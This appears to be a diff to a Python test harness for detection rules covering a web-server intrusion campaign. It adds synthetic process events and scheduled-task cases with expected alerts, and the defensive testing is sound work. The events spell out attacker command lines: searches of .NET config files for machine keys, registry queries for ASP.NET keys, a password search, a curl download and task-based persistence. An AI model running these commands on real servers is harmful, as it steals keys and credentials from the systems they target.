@@ -60,6 +60,9 @@ DOWNLOAD = "proc_creation_win_nemesiis_w3wp_download_tool"
 COMPILER = "proc_creation_win_nemesiis_w3wp_compiler_cmdline"
 UNUSUAL = "proc_creation_win_nemesiis_w3wp_unusual_child"
 TOOLS = "file_event_win_nemesiis_tooling_on_disk"
+KEYS = "proc_creation_win_nemesiis_machinekey_theft"
+LAUNCHER = "proc_creation_win_nemesiis_w3wp_payload_launcher"
+WORM_TASK = "win_security_nemesiis_autohunt_task"
 
 W3WP = r"C:\Windows\System32\inetsrv\w3wp.exe"
 W3WP_CLI = r'c:\windows\system32\inetsrv\w3wp.exe -ap "DefaultAppPool" -v "v4.0"'
@@ -157,6 +160,33 @@ EVENTS = [
     proc("P37", r"C:\Windows\System32\schtasks.exe", "schtasks.exe /create /tn MicrosoftEdgeUpdateTask3fa9_x /tr x.cmd",
          [], parent=CMD, parent_cli="cmd.exe", orig="schtasks.exe"),
     proc("P38", r"C:\Windows\System32\curl.exe", "curl -s -o C:\\Temp\\a http://203.0.113.9/a", [DOWNLOAD]),
+    # Machine-key theft, as published (Zscaler), and run outside the w3wp.exe tree.
+    proc("P39", CMD, r'cmd.exe /c (echo NEMESIIS1qj1n00&findstr /s /i /c:"machineKey" "C:\Windows\Microsoft.NET'
+         r'\Framework64\v4.0.30319\Config\*.config"&whoami /user) > C:\Windows\TEMP\o_yc0biw.txt 2>&1',
+         [KEYS, MARKER, CANARY, SHELL], audit="xml"),
+    proc("P40", r"C:\Windows\System32\reg.exe", r"reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s",
+         [KEYS], parent=CMD, parent_cli="cmd.exe"),
+    proc("P41", r"C:\Windows\System32\inetsrv\appcmd.exe", "appcmd.exe list config /section:system.web/machineKey",
+         [KEYS], parent=CMD, parent_cli="cmd.exe", audit="classic"),
+    proc("P42", r"C:\Windows\System32\findstr.exe", r"findstr /si /m password C:\inetpub\wwwroot\*", [],
+         parent=CMD, parent_cli="cmd.exe"),
+    proc("P43", r"C:\Windows\System32\inetsrv\appcmd.exe", "appcmd.exe list config /section:system.web/compilation",
+         [], parent=CMD, parent_cli="cmd.exe"),
+    # Payload launchers: MSBuild and Notepad under the IIS worker, the Autohunt loader, Sorry's DeviceHealth project.
+    proc("P44", NET + r"\MSBuild.exe", "MSBuild.exe", [LAUNCHER], audit="xml"),
+    proc("P45", r"C:\Windows\System32\notepad.exe", "notepad.exe", [LAUNCHER]),
+    proc("P46", r"C:\Windows\Temp\iis.exe", r"C:\Windows\Temp\iis.exe", [LAUNCHER], audit="classic"),
+    proc("P47", r"C:\ProgramData\iisadmin.exe.exe", r"C:\ProgramData\iisadmin.exe.exe", [LAUNCHER]),
+    proc("P48", NET + r"\MSBuild.exe",
+         r'MSBuild.exe /nologo /v:q /nr:false /m:1 "C:\ProgramData\DeviceHealth_4fa56c1087\project.xml"', [LAUNCHER],
+         parent=r"C:\Windows\System32\svchost.exe", parent_cli=r"C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule"),
+    proc("P49", NET + r"\MSBuild.exe", r"MSBuild.exe C:\src\App\App.sln /p:Configuration=Release", [],
+         parent=r"C:\Program Files\Microsoft Visual Studio\2022\Common7\IDE\devenv.exe", parent_cli="devenv.exe"),
+    # Markers of later variants that do not print NEMESIIS.
+    proc("P50", CMD, r"cmd.exe /c whoami > %TEMP%\kh_of1a2b 2> %TEMP%\kh_ef1a2b & echo KH-END>>%TEMP%\kh_of1a2b",
+         [MARKER, SHELL]),
+    proc("P51", CMD, "cmd.exe /c hostname & echo ENDNMSS", [MARKER, SHELL]),
+    proc("P52", CMD, "cmd.exe /c echo NMSXMARK", [MARKER, SHELL]),
     file("F01", r"C:\inetpub\wwwroot\_vti_a3f9c1.aspx", W3WP, [VTI]),
     file("F02", r"C:\inetpub\wwwroot\_vti_cnf\default.aspx", W3WP, []),
     file("F03", r"C:\inetpub\wwwroot\_vti_A3F9C1.ASPX", CMD, [VTI]),
@@ -196,6 +226,9 @@ EVENTS = [
     dict(TestCase="T03", kind="task", TaskName=r"\MicrosoftEdgeUpdateTaskBEEF", classic=True, expect=[TASK_EVT]),
     dict(TestCase="T04", kind="task", TaskName=r"\MicrosoftEdgeUpdateTask12345", expect=[]),
     dict(TestCase="T05", kind="task", TaskName=r"\MicrosoftEdgeUpdateTask3fa9", event_id=4702, expect=[]),
+    dict(TestCase="T06", kind="task", TaskName=r"\WinDefUpd", expect=[WORM_TASK]),
+    dict(TestCase="T07", kind="task", TaskName=r"\WinDefUpdBoot", classic=True, expect=[WORM_TASK]),
+    dict(TestCase="T08", kind="task", TaskName=r"\WinDefUpdate", expect=[]),
 ]
 
 
@@ -256,9 +289,9 @@ def check_process_lists():
     with open(os.path.join(ROOT, "scripts", "nemesiis_host_check.ps1"), encoding="utf-8") as f:
         ps = f.read()
     lists = {n: set(re.findall(r"'([\w.]+\.exe)'", re.search(rf"^\${n} = (.+)$", ps, re.M).group(1)))
-             for n in ("normal", "downloaders", "shells")}
-    want = {SHELL: lists["shells"], DOWNLOAD: lists["downloaders"],
-            UNUSUAL: lists["normal"] | lists["downloaders"] | lists["shells"]}
+             for n in ("normal", "downloaders", "shells", "payloads")}
+    want = {SHELL: lists["shells"], DOWNLOAD: lists["downloaders"], LAUNCHER: lists["payloads"],
+            UNUSUAL: lists["normal"] | lists["downloaders"] | lists["shells"] | lists["payloads"]}
     problems = []
     for rule, names in want.items():
         for form in FORMS:
@@ -364,7 +397,7 @@ def main():
         names = types.SimpleNamespace(VBC=VBC, CANARY=CANARY, MARKER=MARKER, SHELL=SHELL, FILES=FILES, VTI=VTI,
                                       POTATO=POTATO, TASK_CLI=TASK_CLI, TASK_EVT=TASK_EVT, DNS=DNS, IP=IP,
                                       HASHES=HASHES, DOWNLOAD=DOWNLOAD, COMPILER=COMPILER, UNUSUAL=UNUSUAL,
-                                      TOOLS=TOOLS)
+                                      TOOLS=TOOLS, KEYS=KEYS, LAUNCHER=LAUNCHER, WORM_TASK=WORM_TASK)
         events = scenario_enterprise.generate(names)
         print(f"enterprise scenario ({len(events)} events):")
         for p in check_expectations(events):
